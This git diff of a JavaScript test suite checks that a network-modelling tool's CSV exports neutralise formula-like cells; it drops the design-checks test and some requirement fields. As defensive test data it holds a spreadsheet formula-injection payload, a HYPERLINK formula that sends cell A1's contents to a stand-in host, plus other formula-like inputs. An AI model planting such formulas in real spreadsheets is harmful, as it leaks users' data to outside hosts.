@@ -8,10 +8,8 @@ import { validate, load, example } from './helpers.mjs';
 const CSV = load('model/csv.js');
 const A = load('analysis/addressing.js');
 const F = load('analysis/failure.js');
-const E = load('analysis/expectations.js');
 const UA = load('ui/addressing.js');
 const US = load('ui/spof.js');
-const UD = load('ui/design-checks.js');
 
 const model = (text) => {
   const r = validate.loadModel(text);
@@ -92,23 +90,6 @@ test('number cells stay numbers, negative ones too; what is not a finite number 
 const HOSTILE = '=HYPERLINK("https://example.invalid/?"&A1,"x")';
 const HOSTILE_CELL = "'" + HOSTILE;
 
-test('design checks CSV: a formula-like expectation name is neutralised, the other cells are unchanged', () => {
-  const text = example('private-house.yaml');
-  const name = "name: Guests can't manage the access points";
-  assert.ok(text.includes(name));
-  const plain = model(text);
-  const hostile = model(text.replace(name, `name: '${HOSTILE}'`).replace('name: The laptop resolves names', "name: '-1 + 2'"));
-  const before = UD.designCsv(plain, E.evaluateExpectations(plain), false).split('\r\n');
-  const after = UD.designCsv(hostile, E.evaluateExpectations(hostile), false).split('\r\n');
-  assert.equal(after.length, before.length);
-  const row = (lines, id) => cells(lines.find((l) => l.startsWith(id + ',')));
-  assert.equal(row(after, 'guest-no-mgmt')[1], HOSTILE_CELL);
-  assert.equal(row(after, 'laptop-dns')[1], "'-1 + 2");
-  // everything but the two names is what the unchanged model gives
-  for (const id of ['guest-no-mgmt', 'laptop-dns']) assert.deepEqual(row(after, id).filter((_, i) => i !== 1), row(before, id).filter((_, i) => i !== 1));
-  for (const id of ['laptop-nas', 'tv-control']) assert.deepEqual(row(after, id), row(before, id));
-});
-
 test('addressing CSV: a formula-like network label is neutralised; numbers and plain text are unchanged', () => {
   const text = example('private-house.yaml');
   const label = 'label: Internal,';
@@ -139,13 +120,12 @@ test('single points of failure CSV: text cells neutralised, counts stay numbers 
   const head = cells(csv[0]);
   assert.ok(csv.slice(1, -1).every((l) => cells(l)[head.indexOf('context')] === "'+ctx"));
   // a row with formula-like text and negative counts (as no model gives them: the encoder decides by type)
-  const fake = { ...rows[0], element: '=1+1', type: '@x', cuts: '-a', relations: '\tb', devicesCut: -1, relationsDown: -2, paths: -5, impact: -3, service: -4, serviceText: '+s', reqs: 0, reqText: 'plain, text' };
+  const fake = { ...rows[0], element: '=1+1', type: '@x', cuts: '-a', relations: '\tb', devicesCut: -1, relationsDown: -2, paths: -5, impact: -3, service: -4, serviceText: '+s' };
   const line = cells(US.spofCsv([fake], 'c').split('\n')[1]);
-  assert.deepEqual(line, ["'=1+1", "'@x", "'-a", "'\tb", '-1', '-2', '-5', '-3', '-4', "'+s", '0', 'plain, text', 'c']);
+  assert.deepEqual(line, ["'=1+1", "'@x", "'-a", "'\tb", '-1', '-2', '-5', '-3', '-4', "'+s", 'c']);
   // null counts (not checked yet) are empty cells, as before
-  const unchecked = cells(US.spofCsv([{ ...fake, service: null, reqs: null }], 'c').split('\n')[1]);
+  const unchecked = cells(US.spofCsv([{ ...fake, service: null }], 'c').split('\n')[1]);
   assert.equal(unchecked[head.indexOf('services_unavailable')], '');
-  assert.equal(unchecked[head.indexOf('requirements_unsatisfied')], '');
 });
 
 test('text cells: a formula start after a semicolon is neutralised too (spreadsheets whose list separator is ";")', () => {
